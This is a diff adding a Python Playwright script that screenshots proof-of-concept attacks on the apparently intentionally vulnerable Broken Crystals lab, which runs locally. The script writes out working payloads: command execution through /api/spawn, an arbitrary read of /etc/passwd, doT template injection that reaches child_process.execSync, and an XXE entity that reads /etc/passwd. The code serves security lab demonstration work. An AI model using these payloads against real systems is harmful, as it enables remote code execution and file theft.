@@ -1,0 +1,86 @@
+#!/usr/bin/env python3
+"""Capture PoC screenshots for the Broken Crystals lab (local only)."""
+import argparse
+import sys
+from pathlib import Path
+
+from playwright.sync_api import sync_playwright
+
+HERE = Path(__file__).resolve().parent
+SHOTS = HERE / "screenshots"
+
+
+def save(page, name, full=True):
+    SHOTS.mkdir(exist_ok=True)
+    path = SHOTS / name
+    page.screenshot(path=str(path), full_page=full)
+    print(f"wrote {path}")
+
+
+def post_page(page, title, url, payload):
+    page.set_content(
+        "<body style='font:14px system-ui;background:#101418;color:#e6edf3;"
+        "padding:24px'><h2></h2><p id='meta'></p><pre id='out' "
+        "style='background:#0d1117;padding:12px;white-space:pre-wrap'>"
+        "running…</pre></body>")
+    page.evaluate(
+        """async ({title, url, payload}) => {
+            document.querySelector('h2').textContent = title;
+            document.getElementById('meta').textContent =
+              'POST ' + url + '  body=' + JSON.stringify(payload);
+            const r = await fetch(url, {method:'POST',
+              headers:{'Content-Type':'text/plain'}, body: payload});
+            const text = await r.text();
+            document.getElementById('out').textContent =
+              'HTTP ' + r.status + '\\n\\n' + text;
+        }""",
+        {"title": title, "url": url, "payload": payload})
+
+
+def main():
+    ap = argparse.ArgumentParser()
+    ap.add_argument("--base", default="http://127.0.0.1:3000")
+    args = ap.parse_args()
+
+    with sync_playwright() as p:
+        browser = p.chromium.launch(
+            executable_path="/usr/bin/google-chrome", headless=True,
+            args=["--no-sandbox", "--disable-dev-shm-usage"])
+        page = browser.new_page(viewport={"width": 1400, "height": 1000})
+
+        page.goto((HERE / "poc.html").as_uri())
+        page.wait_for_timeout(800)
+        save(page, "01-overview.png")
+
+        page.goto(f"{args.base}/api/spawn?command=id")
+        save(page, "02-command-execution.png", full=False)
+
+        page.goto(f"{args.base}/api/file?path=/etc/passwd&type=text/plain")
+        save(page, "03-arbitrary-file-read.png", full=False)
+
+        post_page(page, "SSTI in /api/render — doT template evaluation",
+                  f"{args.base}/api/render", "{{=7*7}}")
+        page.wait_for_timeout(800)
+        save(page, "04-ssti-math.png", full=False)
+
+        rce = ('{{= global.process.mainModule.require("child_process")'
+               '.execSync("id").toString() }}')
+        post_page(page, "SSTI in /api/render — JavaScript execution",
+                  f"{args.base}/api/render", rce)
+        page.wait_for_timeout(800)
+        save(page, "05-ssti-rce.png", full=False)
+
+        xxe = ('<?xml version="1.0"?>\n'
+               '<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>\n'
+               '<foo>&xxe;</foo>')
+        post_page(page, "XXE in /api/metadata — external entity file read",
+                  f"{args.base}/api/metadata", xxe)
+        page.wait_for_timeout(800)
+        save(page, "06-xxe.png", full=False)
+
+        browser.close()
+    return 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
